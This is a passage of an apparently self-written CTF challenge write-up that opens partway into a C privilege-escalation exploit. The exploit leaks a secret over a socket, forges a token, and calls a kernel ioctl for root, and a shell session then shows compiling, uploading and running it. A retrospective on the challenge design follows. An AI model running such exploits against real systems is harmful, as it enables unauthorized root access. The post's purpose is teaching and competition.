+    connect(s, (void*)&amp;a, sizeof(a));
+    char buf[4096]; read(s, buf, sizeof(buf));        /* banner */
+    write(s, "DEBUG\n", 6);
+    buf[read(s, buf, sizeof(buf))] = 0;
+    unsigned char E[32]; char *p = strstr(buf, "boot_secret: ") + 13;
+    for (int i = 0; i &lt; 32; i++) { unsigned b; sscanf(p+2*i,"%02x",&amp;b); E[i]=b; }
+
+    /* 2. recover S = E XOR K_d */
+    unsigned char S[32];
+    for (int i = 0; i &lt; 32; i++) S[i] = E[i] ^ k_d[i];
+
+    /* 3. token = SHA-256(CONST_so || CONST_smb || S) */
+    unsigned char in[64], token[32];
+    memcpy(in, const_so, 16); memcpy(in+16, const_smb, 16); memcpy(in+32, S, 32);
+    sha256(in, 64, token);
+
+    /* 4. ioctl: kernel verifies token, flips creds to uid 0 */
+    int fd = open("/dev/integrity", O_RDWR);
+    ioctl(fd, IOCTL_GIVE_ROOT, token);
+
+    /* 5. check uid, spawn root shell */
+    if (getuid() == 0) execl("/bin/sh", "sh", NULL);
+}</code></pre>
+<p>The listing leaves out the includes, the three constants and the <code>sha256()</code> function.</p>
+<p>Compile the exploit with static linking. Upload it to the target. Run it.</p>
+<pre><code># build static on attacker machine
+$ gcc -Wall -static -o exploit exploit.c
+
+# upload and run on target
+$ scp -i id_ed25519 exploit sambauser@&lt;target&gt;:/tmp/
+$ ssh -i id_ed25519 sambauser@&lt;target&gt;
+sambauser@windows-1:~$ /tmp/exploit
+# whoami
+root
+# echo "owned" &gt; /root/koth.txt   # privilege-escalation claim</code></pre>
+<p>Honestly was really fun to write this challenge, mostly because it came from a 3AM idea of how can I get a service to pretend to be something it’s not, and also because EternalBlue is like textbook pentesting.</p>
+
+<h2>Retrospective/Questions</h2>
+
+<h3>How the box did itself, and if anyone got root?</h3>
+<p>Box was unsolved, partly my fault for being super antagonistic in terms of the box design itself, as well as putting a bounty of 50$ on the box for root. No one got it past Initial Access, and even then I gave the team a hint to be like you should probably nmap it and then run it through sambaclient or something.</p>
+
+<h3>What would I change for the future?</h3>
+<p>The difficulty was a pretty interesting angle, I think the Initial Access, was way too easy contrasting with the LPE. Probably next time, I would roll my own SMB protocol and give them a spec sheet on how it’s implemented so they can do more novel pentesting. I also think the give_root call was interesting, but I would rather find a way to keep the SMB theme going by maybe doing a n-day LPE via ksmbd or something of that sort.</p>
+
+<h3>The hardest part about building it?</h3>
+<p>Actually the SMB response forging, I ran into so many issues of just not populating the fingerprint with stuff, and going back and forth about the “best” way to pretend that it’s Windows 7 since I had a halfway baked point where the OS fingerprint said Linux but it also said SMBv1.</p>
+
+<p>Shout out to Odessa for helping me not go insane building this box, Miller for actually hosting the competition.</p>
+      </article>
+    </div>
+  </div>
+
+</div>
+
+<div class="taskbar">
+  <div class="start-btn">
+    <span class="start-flag"><svg viewBox="0 0 20 18"><rect x="1" y="1" width="8" height="7" fill="#FF0000" rx="1"/><rect x="11" y="1" width="8" height="7" fill="#00A2ED" rx="1"/><rect x="1" y="10" width="8" height="7" fill="#00A651" rx="1"/><rect x="11" y="10" width="8" height="7" fill="#FFB900" rx="1"/></svg></span>
+    start
+  </div>
+  <div class="tb-links">
+    <a href="/" class="tb-link">home</a>
+    <a href="/blog/" class="tb-link">blog</a>
+    <a href="https://github.com/ol2764RIT" class="tb-link">github</a>
+    <a href="mailto:lazarioleg97@gmail.com" class="tb-link">email</a>
+  </div>
+  <div class="tray" id="clock"></div>
+</div>
+
+<script>
+(function(){
+  var ck=document.getElementById("clock");
+  function tick(){
+    var d=new Date();
+    ck.textContent=d.toLocaleTimeString([],{hour:"numeric",minute:"2-digit"});
+  }
+  tick();setInterval(tick,30000);
+})();
+</script>
+</body>
+</html>
